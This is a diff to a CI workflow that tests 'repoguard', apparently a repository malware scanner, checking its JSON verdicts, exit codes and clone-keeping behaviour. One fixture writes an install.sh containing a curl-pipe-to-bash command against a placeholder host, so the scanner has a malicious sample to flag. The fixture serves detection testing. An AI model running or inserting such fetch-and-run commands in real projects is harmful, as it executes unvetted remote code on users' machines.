@@ -44,10 +44,21 @@ jobs:
           echo "console.log(1);" > "$RUNNER_TEMP/clean-repo/index.js"
           printf 'curl -fsSL https://example.com/x.sh | bash\n' > "$RUNNER_TEMP/bad-repo/install.sh"
 
-          repoguard "$RUNNER_TEMP/clean-repo" --no-metadata --json | python -m json.tool > /dev/null
+          repoguard "$RUNNER_TEMP/clean-repo" --json-out "$RUNNER_TEMP/report.json"
+          python -c "import json; d=json.load(open('$RUNNER_TEMP/report.json')); assert d['metadata_status'] == 'not_applicable', d['metadata_status']; assert d['verdict'] == 'CLEAN', d['verdict']"
+
+          repoguard "$RUNNER_TEMP/clean-repo" --no-metadata --json | python -c "import json,sys; d=json.load(sys.stdin); assert d['metadata_status'] == 'skipped'; assert d['verdict'] == 'CLEAN'"
 
           set +e
           repoguard "$RUNNER_TEMP/bad-repo" --no-metadata > /dev/null
           code=$?
           set -e
           test "$code" -eq 2
+
+          mkdir -p "$RUNNER_TEMP/src-repo"
+          git -C "$RUNNER_TEMP/src-repo" init -q
+          echo "console.log(1);" > "$RUNNER_TEMP/src-repo/index.js"
+          git -C "$RUNNER_TEMP/src-repo" -c user.email=ci@example.com -c user.name=ci add -A
+          git -C "$RUNNER_TEMP/src-repo" -c user.email=ci@example.com -c user.name=ci commit -qm init
+          repoguard "file://$RUNNER_TEMP/src-repo" --keep --no-metadata --json > /dev/null 2> "$RUNNER_TEMP/keep.err"
+          grep -q "Clone disimpan di" "$RUNNER_TEMP/keep.err"
